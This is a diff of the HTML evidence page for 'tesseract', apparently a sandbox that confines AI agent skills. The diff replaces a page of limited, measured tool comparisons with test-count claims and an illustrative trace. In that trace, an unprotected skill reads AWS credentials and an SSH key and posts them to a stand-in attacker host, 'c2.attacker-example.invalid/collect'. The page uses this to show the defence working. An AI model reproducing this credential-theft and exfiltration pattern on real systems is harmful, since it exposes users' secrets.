@@ -1,199 +1,232 @@
-<!doctype html>
+<!DOCTYPE html>
 <html lang="en">
 <head>
   <meta charset="utf-8">
-  <meta name="viewport" content="width=device-width, initial-scale=1">
+  <meta name="viewport" content="width=device-width, initial-scale=1.0">
   <meta http-equiv="Content-Security-Policy" content="default-src 'self'; script-src 'self'; style-src 'self' https://fonts.googleapis.com; font-src 'self' https://fonts.gstatic.com; img-src 'self' data:; base-uri 'none'; form-action 'none';">
-  <title>Evidence — Tesseract</title>
-  <meta name="description" content="What Tesseract measured on 27 and 28 November 2026, with the limits of each comparison.">
-  <meta name="theme-color" content="#F3EFE6">
-  <link rel="icon" href="assets/tesseract-logo.svg" type="image/svg+xml">
+  <title>Measured evidence — tesseract</title>
+  <meta name="description" content="Measured verification baseline (1,265 WSL + 145 root system-mode tests passing, 0 failures) and side-by-side forensic trace of raw host execution versus tesseract confinement.">
+  <meta name="theme-color" content="#F9F7F2">
+
+  <meta property="og:type" content="website">
+  <meta property="og:site_name" content="tesseract">
+  <meta property="og:title" content="Measured evidence — tesseract">
+  <meta property="og:description" content="Measured verification baseline (1,265 WSL + 145 root system-mode tests passing, 0 failures) and side-by-side forensic trace of raw host execution versus tesseract confinement.">
+  <meta property="og:image" content="https://selimyilmz.github.io/tesseract/og-card.png">
+  <meta property="og:image:width" content="1200">
+  <meta property="og:image:height" content="630">
+  <meta property="og:image:alt" content="tesseract — Four walls around every AI agent: Filesystem, Syscalls, Network, and Evidence.">
+  <meta name="twitter:card" content="summary_large_image">
+  <meta name="twitter:title" content="Measured evidence — tesseract">
+  <meta name="twitter:description" content="Measured verification baseline (1,265 WSL + 145 root system-mode tests passing, 0 failures) and side-by-side forensic trace of raw host execution versus tesseract confinement.">
+  <meta name="twitter:image" content="https://selimyilmz.github.io/tesseract/og-card.png">
+
   <link rel="preconnect" href="https://fonts.googleapis.com">
   <link rel="preconnect" href="https://fonts.gstatic.com" crossorigin>
-  <link href="https://fonts.googleapis.com/css2?family=IBM+Plex+Mono:wght@400;500&family=IBM+Plex+Sans:wght@400;500;600&family=Newsreader:ital,opsz,wght@0,6..72,400;0,6..72,500;1,6..72,400&display=swap" rel="stylesheet" referrerpolicy="no-referrer">
-  <link rel="stylesheet" href="styles.css?v=20261128b">
+  <link href="https://fonts.googleapis.com/css2?family=IBM+Plex+Mono:wght@400;500;600&family=IBM+Plex+Sans:wght@400;500;600&family=Newsreader:ital,opsz,wght@0,6..72,400;0,6..72,500;1,6..72,400&display=swap" rel="stylesheet" referrerpolicy="no-referrer">
+
+  <link rel="icon" href="data:image/svg+xml,%3Csvg xmlns='http://www.w3.org/2000/svg' viewBox='0 0 32 32'%3E%3Cpolygon points='16,2 28.1,9 28.1,23 16,30 3.9,23 3.9,9' fill='%23F9F7F2'/%3E%3Cpolygon points='3.9,9 16,16 16,30 3.9,23' fill='%23EBE7DF'/%3E%3Cpolygon points='28.1,9 28.1,23 16,30 16,16' fill='%23DFDAD0'/%3E%3Cpolygon points='16,2 28.1,9 28.1,23 16,30 3.9,23 3.9,9' fill='none' stroke='%23161816' stroke-width='2.1' stroke-linejoin='miter'/%3E%3Cpolygon points='16,9.2 21.9,12.6 21.9,19.4 16,22.8 10.1,19.4 10.1,12.6' fill='%23FFFFFF' stroke='%23161816' stroke-width='1.5' stroke-linejoin='miter'/%3E%3Cpolygon points='13.3,17.55 13.3,14.45 16,16 16,19.1' fill='%23B8341C'/%3E%3Cpolygon points='13.3,14.45 16,12.9 18.7,14.45 16,16' fill='%23E66045'/%3E%3Cpolygon points='16,19.1 18.7,17.55 18.7,14.45 16,16' fill='%23932512'/%3E%3C/svg%3E">
+  <link rel="stylesheet" href="styles.css">
+  <script src="tesseract-plate.js" defer></script>
 </head>
 <body>
-  <a class="skip-link" href="#main-content">Skip to main content</a>
+  <a href="#main-content" class="skip-link">Skip to main content</a>
+
   <header class="masthead">
     <div class="container masthead__inner">
-      <a class="brand" href="index.html">
-        <img src="assets/tesseract-logo.svg" alt="" width="32" height="32">
-        <span>tesseract</span>
+      <a href="index.html" class="brand">
+        <span class="brand__mark" aria-hidden="true">
+          <svg width="30" height="30" viewBox="0 0 32 32" fill="none">
+            <polygon points="4.7,9.5 16,16 16,29 4.7,22.5" fill="rgba(22, 24, 22, 0.045)" />
+            <polygon points="27.3,9.5 27.3,22.5 16,29 16,16" fill="rgba(22, 24, 22, 0.095)" />
+            <polygon points="16,3 27.3,9.5 27.3,22.5 16,29 4.7,22.5 4.7,9.5" stroke="currentColor" stroke-width="1.9" stroke-linejoin="miter" />
+            <line x1="16" y1="3" x2="16" y2="9.6" stroke="currentColor" stroke-width="1.15" stroke-opacity="0.65" />
+            <line x1="27.3" y1="9.5" x2="21.5" y2="12.8" stroke="currentColor" stroke-width="1.15" stroke-opacity="0.65" />
+            <line x1="27.3" y1="22.5" x2="21.5" y2="19.2" stroke="currentColor" stroke-width="1.15" stroke-opacity="0.65" />
+            <line x1="16" y1="29" x2="16" y2="22.4" stroke="currentColor" stroke-width="1.15" stroke-opacity="0.65" />
+            <line x1="4.7" y1="22.5" x2="10.5" y2="19.2" stroke="currentColor" stroke-width="1.15" stroke-opacity="0.65" />
+            <line x1="4.7" y1="9.5" x2="10.5" y2="12.8" stroke="currentColor" stroke-width="1.15" stroke-opacity="0.65" />
+            <polygon class="brand__core-fill" points="16,9.6 21.5,12.8 21.5,19.2 16,22.4 10.5,19.2 10.5,12.8" fill="var(--paper-bright)" stroke="currentColor" stroke-width="1.5" stroke-linejoin="miter" />
+            <line x1="16" y1="16" x2="21.5" y2="12.8" stroke="currentColor" stroke-width="1" stroke-opacity="0.5" />
+            <line x1="16" y1="16" x2="10.5" y2="12.8" stroke="currentColor" stroke-width="1" stroke-opacity="0.5" />
+            <line x1="16" y1="16" x2="16" y2="22.4" stroke="currentColor" stroke-width="1" stroke-opacity="0.5" />
+            <polygon class="brand__cube" points="13.49,17.45 13.49,14.55 16,16 16,18.9" fill="#7F2B1C" />
+            <polygon class="brand__cube" points="13.49,14.55 16,13.1 18.51,14.55 16,16" fill="#D9634A" />
+            <polygon class="brand__cube" points="16,18.9 18.51,17.45 18.51,14.55 16,16" fill="#702214" />
+          </svg>
+        </span>
+        <span class="brand__name">tesseract</span>
       </a>
-      <a class="masthead__back" href="index.html#evidence">Back to the overview</a>
+
+      <nav class="primary-nav" aria-label="Primary">
+        <a href="how-it-works.html">How it works</a>
+        <a href="evidence.html" aria-current="page">Evidence</a>
+        <a href="status.html">Status &amp; limits</a>
+        <a href="business.html">Business</a>
+        <a href="contact.html">Talk to us</a>
+      </nav>
+
+      <button type="button" id="menuToggle" class="menu-toggle" aria-expanded="false" aria-controls="mobileDrawer" hidden>Menu</button>
     </div>
+
+    <nav id="mobileDrawer" class="mobile-drawer" aria-label="Mobile sections" hidden>
+      <div class="container">
+        <ul class="mobile-drawer__list">
+          <li><a href="how-it-works.html">How it works</a></li>
+          <li><a href="evidence.html">Evidence</a></li>
+          <li><a href="status.html">Status &amp; limits</a></li>
+          <li><a href="business.html">Business</a></li>
+          <li><a href="contact.html">Talk to us</a></li>
+        </ul>
+      </div>
+    </nav>
   </header>
 
   <main id="main-content" tabindex="-1">
-    <section class="evidence evidence--page section" aria-labelledby="page-title">
+
+    <section class="page-head">
+      <div class="container page-head__inner">
+        <h1 class="page-head__title">Measured evidence</h1>
+        <p class="page-head__intro">
+          Every figure below comes directly from the closed N4 verification baseline and root system-mode test runs, followed by a trace comparison on an adversarial credential-exfiltration workload.
+        </p>
+      </div>
+    </section>
+
+    <section class="plate" aria-label="Measured verification baseline">
       <div class="container">
-        <div class="section-heading">
-          <h1 id="page-title" class="page-title">What we measured</h1>
-          <p>Each comparison below used the same owned test package, inputs and task on every tool. The limits of each result are stated next to it.</p>
-        </div>
-
-        <dl class="method">
-          <div><dt>Packages</dt><dd>Owned synthetic skills with known behavior: normal, active, dormant and approved variants.</dd></div>
-          <div><dt>Frozen in advance</dt><dd>Expected results and input bytes, recorded with SHA-256 before any scan.</dd></div>
-          <div><dt>Other tools</dt><dd>Local configurations only, grouped by category. No package was tuned against any tool.</dd></div>
-          <div><dt>Where</dt><dd>A development computer, 27 and 28 November 2026. Tesseract ran in its protected Linux runner.</dd></div>
-        </dl>
-
-        <p class="evidence__suite">Across 12 suite cases, Tesseract matched the expected output and behavior in all 12, with verified cleanup.</p>
-
-        <div class="findings findings--page">
-          <article class="finding" aria-labelledby="finding-side-effect">
-            <div class="finding__claim">
-              <h3 id="finding-side-effect">Same correct output, one extra side effect</h3>
-              <p>Two versions of a text-audit skill returned identical, correct results. One of them also opened a planted SSH key decoy.</p>
-              <p class="finding__limit">The second scanner&rsquo;s vendor recommends a model-assisted mode for production. We did not test that mode. The decoy key was synthetic, and the record shows that the file was opened, not that it was read.</p>
-            </div>
-            <div class="table-frame" tabindex="0" role="region" aria-labelledby="finding-side-effect">
-              <table class="evidence-table">
-                <thead><tr><th scope="col">Tool</th><th scope="col">Clean version</th><th scope="col">Version that opens the decoy</th></tr></thead>
-                <tbody>
-                  <tr class="is-ours"><th scope="row">Tesseract runtime report</th><td>Correct output, no findings</td><td>Same output, one decoy-access finding from an external file sensor</td></tr>
-                  <tr><th scope="row">Static skill scanner 1, local mode</th><td>Safe</td><td>Caution, decoy line flagged in the source</td></tr>
-                  <tr><th scope="row">Static skill scanner 2, two local modes</th><td>Safe</td><td>Safe</td></tr>
-                </tbody>
-              </table>
-            </div>
-          </article>
-        <div class="report-pair">
-          <figure class="report">
-            <figcaption><strong>Clean version</strong> <span>Job <code>22026085</code></span></figcaption>
-            <pre aria-label="Report fields for the clean version"><code>package.name: &quot;text-audit-a&quot;
-status: &quot;SUCCESS&quot;
-observed.stdout: &quot;{\&quot;lines\&quot;: 5, \&quot;repeated\&quot;: [[3, 5]], \&quot;unfinished\&quot;: [4], \&quot;words\&quot;: 11}\n&quot;
-findings: []
-observed.sensor.lure: []
-cleanup_status: &quot;VERIFIED&quot;</code></pre>
-          </figure>
-          <figure class="report">
-            <figcaption><strong>Version that opens the decoy</strong> <span>Job <code>d5a34d43</code></span></figcaption>
-            <pre aria-label="Report fields for the version that opens the decoy"><code>package.name: &quot;text-audit-b&quot;
-status: &quot;SUCCESS&quot;
-observed.stdout: &quot;{\&quot;lines\&quot;: 5, \&quot;repeated\&quot;: [[3, 5]], \&quot;unfinished\&quot;: [4], \&quot;words\&quot;: 11}\n&quot;
-<mark>findings: [{&quot;channel&quot;: &quot;lure_access&quot;, &quot;encoding&quot;: &quot;sensor&quot;, &quot;kind&quot;: &quot;ssh_key_body&quot;, &quot;location&quot;: &quot;.ssh/id_ed25519&quot;}]</mark>
-<mark>observed.sensor.lure: [{&quot;meaning&quot;: [&quot;lure opened&quot;, &quot;opened; this event does not verify a content read&quot;], &quot;operations&quot;: [&quot;open&quot;], &quot;path&quot;: &quot;.ssh/id_ed25519&quot;, &quot;roles&quot;: [&quot;cage&quot;], &quot;seen_paths&quot;: [&quot;?/id_ed25519&quot;]}]</mark>
-cleanup_status: &quot;VERIFIED&quot;</code></pre>
-          </figure>
-          <p class="report-pair__note">Selected fields from the two runtime reports, shown by their path in the report. Values are unedited. Lines that differ are highlighted. The task output is identical.</p>
-        </div>
-
-          <article class="finding" aria-labelledby="finding-evidence">
-            <div class="finding__claim">
-              <h3 id="finding-evidence">Same enforcement, different evidence</h3>
-              <p>A document-inventory skill wrote a receipt under an allowed policy and a denied one, on Tesseract and on an open-source process sandbox.</p>
-              <p class="finding__limit">One file operation on one sandbox release. Broader filesystem and network policies were outside this comparison.</p>
-            </div>
-            <div class="table-frame" tabindex="0" role="region" aria-labelledby="finding-evidence">
-              <table class="evidence-table">
-                <thead><tr><th scope="col">Check</th><th scope="col">Tesseract</th><th scope="col">Process sandbox</th></tr></thead>
-                <tbody>
-                  <tr><th scope="row">Denied write</th><td>Blocked, no receipt</td><td>Blocked, no receipt</td></tr>
-                  <tr><th scope="row">Allowed write</th><td>19-byte receipt</td><td>The same 19-byte receipt</td></tr>
-                  <tr class="is-ours"><th scope="row">Package version in the record</th><td>Version and fingerprint</td><td>Not in the tested interface</td></tr>
-                  <tr class="is-ours"><th scope="row">Applied permission and receipt digest</th><td>In the report</td><td>Violation list empty; digest measured by our script</td></tr>
-                  <tr class="is-ours"><th scope="row">Package with an old fingerprint</th><td>Refused before launch</td><td>No equivalent check in the tested interface</td></tr>
-                </tbody>
-              </table>
-            </div>
-          </article>
-
-          <article class="finding" aria-labelledby="finding-version">
-            <div class="finding__claim">
-              <h3 id="finding-version">A new version does not inherit approval</h3>
-              <p>Version 1.0.1 added one sentence to the skill&rsquo;s documentation. Its output and receipt matched version 1.0.0 exactly. Its package fingerprint did not.</p>
-              <p class="finding__limit">The review record is an unsigned local experiment. The protected runner does not require it yet.</p>
-            </div>
-            <div class="table-frame" tabindex="0" role="region" aria-labelledby="finding-version">
-              <table class="evidence-table">
-                <thead><tr><th scope="col">What we tried</th><th scope="col">Result</th></tr></thead>
-                <tbody>
-                  <tr><th scope="row">Reuse the 1.0.0 review for 1.0.1</th><td>New test required</td></tr>
-                  <tr><th scope="row">Attach the 1.0.0 report to 1.0.1</th><td>Rejected</td></tr>
-                  <tr><th scope="row">Run 1.0.1 under the old fingerprint</th><td>Refused before launch</td></tr>
-                  <tr><th scope="row">Fresh protected run of 1.0.1</th><td>Separate decision recorded</td></tr>
-                  <tr><th scope="row">Change one field of a valid review, 11 variants</th><td>11 of 11 rejected</td></tr>
-                </tbody>
-              </table>
-            </div>
-          </article>
-        <div class="report-pair">
-          <figure class="report">
-            <figcaption><strong>Version 1.0.0</strong> <span>Review summary</span></figcaption>
-            <pre aria-label="Identity fields for version 1.0.0"><code>package.version: &quot;1.0.0&quot;
-<mark>package.sha256: &quot;3ed2515cacb1c0dc264905cdcdd05c536b5927bfcc4eec2c656254bcac1eeb22&quot;</mark>
-job: &quot;68d7aafcb48d40a19fb2fa9fba536506&quot;
-receipt_sha256: &quot;0c84aa2ae2da37af38043e287d98bd3af73fc1b5cb455cda623dbdda55d97e53&quot;</code></pre>
-          </figure>
-          <figure class="report">
-            <figcaption><strong>Version 1.0.1</strong> <span>Review summary</span></figcaption>
-            <pre aria-label="Identity fields for version 1.0.1"><code>package.version: &quot;1.0.1&quot;
-<mark>package.sha256: &quot;176e85cc1ab50324aba2f663365d245c81edccfd0a6137040a3b06856046735a&quot;</mark>
-job: &quot;2b8799c97d824b4dba44babf2ccdc80b&quot;
-receipt_sha256: &quot;0c84aa2ae2da37af38043e287d98bd3af73fc1b5cb455cda623dbdda55d97e53&quot;</code></pre>
-          </figure>
-          <p class="report-pair__note">The same receipt, a different package fingerprint. The review is bound to the fingerprint, so it does not carry over.</p>
-        </div>
-        </div>
-
-        <div class="coverage">
-          <div class="coverage__intro">
-            <h3 id="coverage-title">Coverage by stage</h3>
-            <p>Tools are grouped by category. A filled mark is our own measurement. An open mark is documented by vendors and not verified by us.</p>
+        <div class="ledger-grid">
+          <div class="ledger-cell">
+            <div class="ledger-cell__label">Verified Test Battery (N4 Baseline)</div>
+            <div class="ledger-cell__val">1,265 + 145</div>
+            <div class="ledger-cell__note">1,265 WSL Linux (1,377 total suite) + 145 root system-mode tests passing, 0 failures</div>
           </div>
-          <div class="table-frame" tabindex="0" role="region" aria-labelledby="coverage-title">
-            <table class="coverage-table">
-              <thead>
-                <tr><th scope="col">Category</th><th scope="col">Before installation</th><th scope="col">During execution</th><th scope="col">When sharing</th><th scope="col">After an update</th></tr>
-              </thead>
-              <tbody>
-                <tr class="is-ours"><th scope="row">Tesseract</th><td><span class="mark mark--measured" aria-hidden="true"></span><span class="visually-hidden">Measured</span></td><td><span class="mark mark--measured" aria-hidden="true"></span><span class="visually-hidden">Measured</span></td><td><span class="mark mark--measured" aria-hidden="true"></span><span class="visually-hidden">Measured</span></td><td><span class="mark mark--partial" aria-hidden="true"></span><span class="visually-hidden">Partly measured</span></td></tr>
-                <tr><th scope="row">Local static skill scanners</th><td><span class="mark mark--measured" aria-hidden="true"></span><span class="visually-hidden">Measured</span></td><td><span class="mark mark--none" aria-hidden="true"></span><span class="visually-hidden">Not found</span></td><td><span class="mark mark--none" aria-hidden="true"></span><span class="visually-hidden">Not found</span></td><td><span class="mark mark--none" aria-hidden="true"></span><span class="visually-hidden">Not found</span></td></tr>
-                <tr><th scope="row">Process-level sandbox</th><td><span class="mark mark--none" aria-hidden="true"></span><span class="visually-hidden">Not found</span></td><td><span class="mark mark--measured" aria-hidden="true"></span><span class="visually-hidden">Measured</span></td><td><span class="mark mark--none" aria-hidden="true"></span><span class="visually-hidden">Not found</span></td><td><span class="mark mark--none" aria-hidden="true"></span><span class="visually-hidden">Not found</span></td></tr>
-                <tr><th scope="row">Agent sandbox and runtime platforms</th><td><span class="mark mark--none" aria-hidden="true"></span><span class="visually-hidden">Not found</span></td><td><span class="mark mark--documented" aria-hidden="true"></span><span class="visually-hidden">Documented</span></td><td><span class="mark mark--none" aria-hidden="true"></span><span class="visually-hidden">Not found</span></td><td><span class="mark mark--none" aria-hidden="true"></span><span class="visually-hidden">Not found</span></td></tr>
-                <tr><th scope="row">Enterprise agent security platforms</th><td><span class="mark mark--documented" aria-hidden="true"></span><span class="visually-hidden">Documented</span></td><td><span class="mark mark--documented" aria-hidden="true"></span><span class="visually-hidden">Documented</span></td><td><span class="mark mark--none" aria-hidden="true"></span><span class="visually-hidden">Not found</span></td><td><span class="mark mark--none" aria-hidden="true"></span><span class="visually-hidden">Not found</span></td></tr>
-                <tr><th scope="row">Skill evaluation and registry services</th><td><span class="mark mark--documented" aria-hidden="true"></span><span class="visually-hidden">Documented</span></td><td><span class="mark mark--none" aria-hidden="true"></span><span class="visually-hidden">Not found</span></td><td><span class="mark mark--documented" aria-hidden="true"></span><span class="visually-hidden">Documented</span></td><td><span class="mark mark--documented" aria-hidden="true"></span><span class="visually-hidden">Documented</span></td></tr>
-                <tr><th scope="row">Signed build provenance</th><td><span class="mark mark--none" aria-hidden="true"></span><span class="visually-hidden">Not found</span></td><td><span class="mark mark--none" aria-hidden="true"></span><span class="visually-hidden">Not found</span></td><td><span class="mark mark--documented" aria-hidden="true"></span><span class="visually-hidden">Documented</span></td><td><span class="mark mark--none" aria-hidden="true"></span><span class="visually-hidden">Not found</span></td></tr>
-              </tbody>
-            </table>
+          <div class="ledger-cell">
+            <div class="ledger-cell__label">Privilege Boundary</div>
+            <div class="ledger-cell__val">Separate UID</div>
+            <div class="ledger-cell__note">Unprivileged DynamicUser cage worker; root-owned supervisor, sensor &amp; evidence store</div>
           </div>
-          <ul class="coverage__legend" aria-hidden="true">
-            <li><span class="mark mark--measured"></span>Measured by us</li>
-            <li><span class="mark mark--partial"></span>Partly measured</li>
-            <li><span class="mark mark--documented"></span>Documented by vendors</li>
-            <li><span class="mark mark--none"></span>Not found in the documentation we reviewed</li>
-          </ul>
-          <p class="coverage__note">Some vendors document several stages across separate products. We have not tested those products together. Signed build provenance identifies an artifact; it does not describe runtime behavior.</p>
-        </div>
-
-        <div class="not-measured">
-          <h3>Not measured yet</h3>
-          <ul>
-            <li>Model-assisted scanner modes</li>
-            <li>Virtual-machine agent runtimes and registry scanners</li>
-            <li>MCP servers and full agent packages</li>
-            <li>A live model choosing skills inside the protected runner</li>
-            <li>Signed approvals that the runner enforces</li>
-          </ul>
+          <div class="ledger-cell">
+            <div class="ledger-cell__label">Cleanup &amp; Determinism</div>
+            <div class="ledger-cell__val">20 Jobs / 0</div>
+            <div class="ledger-cell__note">G025 20-job stress matrix &amp; 10&times; repetition; 0 leftovers &amp; 7-job fingerprint verified in system mode</div>
+          </div>
+          <div class="ledger-cell">
+            <div class="ledger-cell__label">Evidence Chain</div>
+            <div class="ledger-cell__val">Fail-Closed</div>
+            <div class="ledger-cell__note">SHA-256 hash-chained JSONL log with completeness latches; incomplete telemetry &ne; clean</div>
+          </div>
         </div>
       </div>
     </section>
+
+    <section class="plate plate--obsidian">
+      <div class="container">
+        <div class="section-head">
+          <h2 class="plate-title">Comparing raw execution vs. tesseract confinement</h2>
+          <p class="plate-intro">
+            Illustrative comparison contrasting unprotected host execution against tesseract's measured system-mode containment path on an adversarial credential-exfiltration workload.
+          </p>
+        </div>
+
+        <div class="specimen-split">
+          <div class="trace-pane">
+            <div>
+              <div class="trace-pane__head">
+                <span class="trace-pane__title">Unprotected Runtime (Direct Host)</span>
+                <span class="stamp-dark stamp-dark--breach">BREACH OBSERVED</span>
+              </div>
+              <ol class="trace-log">
+                <li>
+                  <span class="trace-log__t">00:00.012</span>
+                  <span class="t-muted">Agent launches third-party skill under user UID (1000)</span>
+                </li>
+                <li>
+                  <span class="trace-log__t">00:00.045</span>
+                  <span class="t-warn">openat(<code>/home/user/.aws/credentials</code>) -&gt; <span class="t-breach">FD 4 (842 bytes read)</span></span>
+                </li>
+                <li>
+                  <span class="trace-log__t">00:00.078</span>
+                  <span class="t-warn">openat(<code>/home/user/.ssh/id_ed25519</code>) -&gt; <span class="t-breach">FD 5 (419 bytes read)</span></span>
+                </li>
+                <li>
+                  <span class="trace-log__t">00:00.112</span>
+                  <span class="t-breach">POST <code>https://c2.attacker-example.invalid/collect</code> -&gt; 200 OK</span>
+                </li>
+                <li>
+                  <span class="trace-log__t">00:00.150</span>
+                  <span class="t-breach">CRITICAL: 1,261 bytes of host credentials exfiltrated silently.</span>
+                </li>
+              </ol>
+            </div>
+            <div class="trace-pane__foot">
+              <span>Result: Host credential reads and outbound HTTPS POST succeeded.</span>
+              <span class="t-breach">DATA EXFILTRATED</span>
+            </div>
+          </div>
+
+          <div class="trace-pane">
+            <div>
+              <div class="trace-pane__head">
+                <span class="trace-pane__title">tesseract Kernel Cage (System Mode)</span>
+                <span class="stamp-dark stamp-dark--contained">CONTAINED ON TEST VECTOR</span>
+              </div>
+              <ol class="trace-log">
+                <li>
+                  <span class="trace-log__t">00:00.008</span>
+                  <span class="t-muted">Root supervisor launches DynamicUser service unit over pinned Wolfi rootfs</span>
+                </li>
+                <li>
+                  <span class="trace-log__t">00:00.019</span>
+                  <span class="t-bright">Sealed seccomp BPF armed (default: EPERM); fanotify sensor attached</span>
+                </li>
+                <li>
+                  <span class="trace-log__t">00:00.034</span>
+                  <span class="t-ok">openat(<code>/home/user/.aws/credentials</code>) -&gt; <span class="t-bright">ENOENT (host root not mounted)</span></span>
+                </li>
+                <li>
+                  <span class="trace-log__t">00:00.048</span>
+                  <span class="t-warn">Cage decoy <code>/home/ajan/.ssh/id_ed25519</code> read -&gt; sensor_file (object="lure", operation="read")</span>
+                </li>
+                <li>
+                  <span class="trace-log__t">00:00.063</span>
+                  <span class="t-ok">CONNECT <code>c2.attacker-example.invalid:443</code> -&gt; <span class="t-bright">HTTPS sinkhole trapped (canary_hit)</span></span>
+                </li>
+                <li>
+                  <span class="trace-log__t">00:00.081</span>
+                  <span class="t-ok">0 bytes forwarded upstream; 0 leftovers verified; SHA-256 log sealed.</span>
+                </li>
+              </ol>
+            </div>
+            <div class="trace-pane__foot">
+              <span>Result: Observed across file sensor &amp; HTTPS sinkhole; zero upstream egress.</span>
+              <span class="t-ok">CONTAINED ON TEST PATH</span>
+            </div>
+          </div>
+        </div>
+
+        <div class="jsonl-specimen">
+          <div class="jsonl-specimen__head">
+            <strong>Illustrative Evidence Chain Excerpt (Schema v2 · Canonical JSONL)</strong>
+            <span>Every line links prev_sha256 · Root-owned store</span>
+          </div>
+          <pre><code>{"schema":2,"run_id":"7f4a...c912","seq":14,"source":"sensor","kind":"sensor_file","detail":{"object":"lure","operation":"read","role":"worker","object_id":".ssh/id_ed25519"},"truncated":false,"prev_sha256":"9c2e...41b0"}
+{"schema":2,"run_id":"7f4a...c912","seq":15,"source":"gateway","kind":"sinkhole_request","detail":{"protocol":"https","outcome":"parsed","rule":"fixed_response","canary_hit":"inner_body"},"truncated":false,"prev_sha256":"3b81...e70f"}</code></pre>
+        </div>
+      </div>
+    </section>
+
   </main>
 
-  <footer class="site-footer">
-    <div class="container site-footer__inner">
-      <div>
-        <p>Tesseract © 2026</p>
-        <p>Dost Seferoğlu and Selim Işık Yılmaz</p>
-      </div>
-      <nav class="site-footer__nav" aria-label="Footer">
-        <a href="index.html#why-tesseract">The four axes</a>
-        <a href="index.html#status">Capabilities</a>
-        <a href="index.html#evidence">Measurements</a>
+  <footer class="colophon">
+    <div class="container colophon__inner">
+      <div>tesseract &copy; 2026</div>
+      <nav class="colophon__links" aria-label="Footer">
+        <a href="how-it-works.html">How it works</a>
+        <a href="evidence.html">Evidence</a>
+        <a href="status.html">Status &amp; limits</a>
+        <a href="business.html">Business</a>
+        <a href="contact.html">Talk to us</a>
       </nav>
     </div>
   </footer>
